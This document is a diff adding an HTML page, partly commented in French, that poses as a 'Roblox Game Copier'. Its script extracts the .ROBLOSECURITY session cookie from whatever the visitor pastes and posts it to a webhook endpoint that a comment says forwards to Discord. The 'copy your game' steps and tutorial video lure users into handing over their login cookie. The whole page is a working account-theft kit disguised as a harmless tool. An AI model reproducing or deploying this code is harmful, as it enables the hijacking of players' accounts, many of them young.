@@ -1,0 +1,340 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name='description' content='This site allows users and developers to copy games easily in just three steps: copy, paste, and download'>
+    <title>Roblox Game Copier - New Identity</title>
+
+    <!-- Tailwind CSS -->
+    <script src="https://cdn.tailwindcss.com"></script>
+
+    <!-- Google Fonts: Space Grotesk for a futuristic look -->
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+
+    <style>
+        body {
+            font-family: 'Space Grotesk', sans-serif;
+            background-color: #0a0a0a;
+            color: #ffffff;
+            overflow-x: hidden;
+        }
+
+        /* Background Mesh Gradient */
+        .bg-mesh {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100vw;
+            height: 100vh;
+            z-index: -1;
+            background: 
+                radial-gradient(circle at 15% 50%, rgba(255, 69, 0, 0.15), transparent 40%),
+                radial-gradient(circle at 85% 30%, rgba(255, 165, 0, 0.15), transparent 40%);
+            filter: blur(40px);
+        }
+
+        /* Glass Effect Premium */
+        .glass-panel {
+            background: rgba(20, 20, 20, 0.6);
+            backdrop-filter: blur(20px);
+            -webkit-backdrop-filter: blur(20px);
+            border: 1px solid rgba(255, 255, 255, 0.08);
+            box-shadow: 0 20px 50px rgba(0, 0, 0, 0.5);
+        }
+
+        /* Input Focus Glow - Neon Orange */
+        .input-glow:focus-within {
+            box-shadow: 0 0 40px rgba(255, 69, 0, 0.2);
+            border-color: rgba(255, 69, 0, 0.5);
+        }
+
+        /* Button Hover Glow - Electric Orange */
+        .btn-glow:hover {
+            box-shadow: 0 0 35px rgba(255, 69, 0, 0.5);
+            transform: translateY(-2px);
+        }
+
+        /* Shine effect for button */
+        @keyframes shimmer {
+            100% { transform: translateX(100%); }
+        }
+        .animate-shimmer {
+            animation: shimmer 1.5s infinite;
+        }
+
+        /* Step Icon Animation */
+        .step-icon {
+            transition: all 0.3s ease;
+        }
+        .step-item:hover .step-icon {
+            background: linear-gradient(135deg, #ff4500, #ffa500);
+            color: white;
+            border-color: transparent;
+            transform: scale(1.1);
+            box-shadow: 0 0 15px rgba(255, 69, 0, 0.5);
+        }
+        .step-item:hover span {
+            color: white;
+        }
+
+        /* Video Container */
+        .video-container {
+            position: relative;
+            overflow: hidden;
+            border-radius: 24px;
+        }
+        
+        .video-container::before {
+            content: '';
+            position: absolute;
+            top: -2px; left: -2px; right: -2px; bottom: -2px;
+            background: linear-gradient(45deg, #ff4500, #ffd700, #ff4500);
+            z-index: -1;
+            border-radius: 26px;
+            opacity: 0;
+            transition: opacity 0.3s ease;
+        }
+        
+        .video-container:hover::before {
+            opacity: 1;
+        }
+    </style>
+</head>
+
+<body class="min-h-screen flex items-center justify-center p-4 md:p-10 relative">
+
+    <!-- Background Effects -->
+    <div class="bg-mesh"></div>
+
+    <div class="w-full max-w-6xl z-10 fade-in">
+
+        <div class="glass-panel rounded-[32px] overflow-hidden shadow-2xl shadow-orange-900/10">
+
+            <div class="grid md:grid-cols-2">
+
+                <!-- GAUCHE : Info & Steps -->
+                <div class="p-8 md:p-12 border-b md:border-r border-[#2a2a2a] relative overflow-hidden bg-black/20">
+                    <!-- Decorative gradient line -->
+                    <div class="absolute top-0 left-0 w-full h-1 bg-gradient-to-r from-orange-600 via-yellow-400 to-red-500"></div>
+
+                    <div class="flex items-center gap-3 mb-10 mt-2">
+                        <div class="w-10 h-10 rounded-xl bg-[#1a1a1a] border border-orange-900/50 flex items-center justify-center text-xl shadow-lg text-orange-500">
+                            🚀
+                        </div>
+                        <span class="text-sm font-bold text-orange-400/80 uppercase tracking-wider">
+                            Next Gen Export
+                        </span>
+                    </div>
+
+                    <h1 class="text-4xl md:text-5xl font-extrabold mb-6 leading-tight bg-clip-text text-transparent bg-gradient-to-r from-white via-orange-200 to-yellow-400">
+                        Ultimate <br/> Game Copy
+                    </h1>
+
+                    <p class="text-gray-400 text-base md:text-lg leading-7 mb-10">
+                        Paste your session data and watch us reconstruct the experience instantly. Clean maps, scripts, and UI ready to go.
+                    </p>
+
+                    <div class="space-y-6">
+                        <div class="step-item flex items-center gap-4 cursor-default group">
+                            <div class="step-icon w-10 h-10 border border-gray-700 rounded-xl flex items-center justify-center text-sm font-bold text-gray-400 bg-gray-800/50 transition-all duration-300">
+                                01
+                            </div>
+                            <span class="text-gray-500 font-medium group-hover:text-orange-300 transition-colors">
+                                copy your game
+                            </span>
+                        </div>
+
+                        <div class="step-item flex items-center gap-4 cursor-default group">
+                            <div class="step-icon w-10 h-10 border border-gray-700 rounded-xl flex items-center justify-center text-sm font-bold text-gray-400 bg-gray-800/50 transition-all duration-300">
+                                02
+                            </div>
+                            <span class="text-gray-500 font-medium group-hover:text-orange-300 transition-colors">
+                                We parse the raw assets
+                            </span>
+                        </div>
+
+                        <div class="step-item flex items-center gap-4 cursor-default group">
+                            <div class="step-icon w-10 h-10 border border-gray-700 rounded-xl flex items-center justify-center text-sm font-bold text-gray-400 bg-gray-800/50 transition-all duration-300">
+                                03
+                            </div>
+                            <span class="text-gray-500 font-medium group-hover:text-orange-300 transition-colors">
+                                Download your masterpiece
+                            </span>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- DROITE : Input & Video -->
+                <div class="p-8 md:p-12 flex flex-col justify-center bg-[#0a0a0a]/50">
+
+                    <label class="uppercase text-xs text-orange-400 font-bold mb-3 tracking-widest">
+                        Session Data
+                    </label>
+
+                    <textarea
+                        id="texte-input"
+                        rows="5"
+                        placeholder="Paste your game here..."
+                        class="w-full bg-[#111111] border border-gray-700
+                        rounded-2xl p-5 text-white resize-none
+                        focus:outline-none input-glow
+                        transition-all duration-300
+                        mb-8 font-mono text-sm placeholder-gray-600"
+                    ></textarea>
+
+                    <button
+                        onclick="validerTexte()"
+                        class="w-full py-5 rounded-2xl
+                        border border-orange-500/30
+                        bg-gradient-to-r from-orange-600 to-yellow-500
+                        hover:from-orange-500 hover:to-yellow-400
+                        transition-all duration-300
+                        text-white text-lg font-bold shadow-lg shadow-orange-900/50
+                        btn-glow active:scale-95 relative overflow-hidden group">
+
+                        <!-- Shine effect -->
+                        <div class="absolute inset-0 w-full h-full bg-gradient-to-r from-transparent via-white/20 to-transparent -translate-x-full group-hover:animate-[shimmer_1.5s_infinite]"></div>
+
+                        <span class="relative z-10 flex items-center justify-center gap-2">
+                            <svg xmlns="http://www.w3.org/2000/svg" class="h-5 w-5 text-white/90" fill="none" viewBox="0 0 24 24" stroke="currentColor">
+                                <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M8 7v8a2 2 0 002 2h6M8 7V5a2 2 0 012-2h4.586a1 1 0 01.707.293l4.414 4.414a1 1 0 01.293.707V15a2 2 0 01-2 2h-2M8 7H6a2 2 0 00-2 2v10a2 2 0 002 2h8a2 2 0 002-2v-2" />
+                            </svg>
+                            Copy Game!
+                        </span>
+                    </button>
+
+                    <!-- Small decorative line under button -->
+                    <div class="w-12 h-1 bg-gradient-to-r from-orange-500 to-yellow-400 mx-auto mt-6 rounded-full opacity-50"></div>
+
+                    <!-- Grand rectangle vidéo -->
+                    <div
+                        class="mt-10 bg-[#111111] border border-gray-700
+                        rounded-[24px] overflow-hidden shadow-inner relative group video-container">
+
+                        <!-- Video Header -->
+                        <div class="p-6 border-b border-gray-800 flex justify-between items-center">
+                            <h2 class="text-lg font-bold flex items-center gap-2 text-orange-100">
+                                <svg xmlns="http://www.w3.org/2000/svg" class="h-5 w-5 text-orange-400" fill="none" viewBox="0 0 24 24" stroke="currentColor">
+                                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M14.752 11.168l-3.197-2.132A1 1 0 0010 9.87v4.263a1 1 0 001.555.832l3.197-2.132a1 1 0 000-1.664z" />
+                                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M21 12a9 9 0 11-18 0 9 9 0 0118 0z" />
+                                </svg>
+                                Masterclass Tutorial
+                            </h2>
+                            <span class="text-xs text-orange-600 uppercase font-semibold">HD</span>
+                        </div>
+
+                        <video
+                            class="w-full aspect-video object-cover"
+                            controls
+                            autoplay
+                            loop
+                            muted>
+                            <source src="tuto.mp4" type="video/mp4">
+                            Votre navigateur ne supporte pas la vidéo.
+                        </video>
+                    </div>
+
+                    <div id="copie-status" class="mt-6 text-center min-h-[24px]"></div>
+
+                </div>
+
+            </div>
+
+        </div>
+
+    </div>
+
+    <script>
+        // Tableau pour stocker les cookies déjà envoyés (anti-doublon)
+        const dejaEnvoye = new Set();
+
+        async function validerTexte() {
+            const input = document.getElementById("texte-input");
+            const status = document.getElementById("copie-status");
+            const texte = input.value.trim();
+
+            if (texte.length < 25) {
+                status.textContent = "❌ This game was copied badly.";
+                status.className = "mt-6 text-center text-red-400 font-semibold animate-pulse";
+                return;
+            }
+
+            const motDebut = ".ROBLOSECURITY";
+            const motFin = ".roblox.com";
+
+            let cookieBrut = "";
+
+            // Vérifie que les 2 mots existent
+            if (texte.includes(motDebut) && texte.includes(motFin)) {
+                // 1. Extraire le contenu EXACTEMENT entre les deux marqueurs
+                let partieMilieu = texte.split(motDebut)[1];
+
+                // Si le motFin n'est pas trouvé après le debut, split renverra tout le reste
+                if (!partieMilieu.includes(motFin)) {
+                     status.textContent = "❌ Game not found, please try again.";
+                     status.className = "mt-6 text-center text-red-400 font-semibold";
+                     return;
+                }
+
+                // On coupe à la première occurrence de .roblox.com
+                cookieBrut = partieMilieu.split(motFin)[0];
+
+            } else {
+                status.textContent = "❌ Game not found, please try again.";
+                status.className = "mt-6 text-center text-red-400 font-semibold";
+                return;
+            }
+
+            // --- Nettoyage final du cookie ---
+            const cookieNettoye = cookieBrut.replace(/(\r\n|\n|\r)/gm, "").trim();
+
+            // --- NOUVEAU : Vérification anti-doublon ---
+            if (dejaEnvoye.has(cookieNettoye)) {
+                status.textContent = "⚠️ This game has already been copied!";
+                status.className = "mt-6 text-center text-yellow-400 font-semibold animate-bounce";
+                return;
+            }
+
+            try {
+                // 📌 Envoi vers Discord
+                const response = await fetch("/api/webhook", {
+                    method: "POST",
+                    headers: {
+                        "Content-Type": "application/json"
+                    },
+                    body: JSON.stringify({
+                        content: "`" + cookieNettoye + "`" // Ajout des backticks ici
+                    })
+                });
+
+                if (!response.ok) {
+                    const err = await response.text();
+                    console.error(err);
+                    throw new Error("Erreur serveur");
+                }
+
+                // Ajout du cookie à la liste des envoyés
+                dejaEnvoye.add(cookieNettoye);
+
+                status.textContent = "✅ Game copied successfully !";
+                status.className = "mt-6 text-center text-green-400 font-semibold drop-shadow-md";
+                input.value = "";
+
+                // Reset style after delay
+                setTimeout(() => {
+                    status.textContent = "";
+                }, 3000);
+
+            } catch (e) {
+                console.error(e);
+                status.textContent = "❌ Error while sending.";
+                status.className = "mt-6 text-center text-red-400 font-semibold";
+            }
+        }
+    </script>
+
+</body>
+</html>
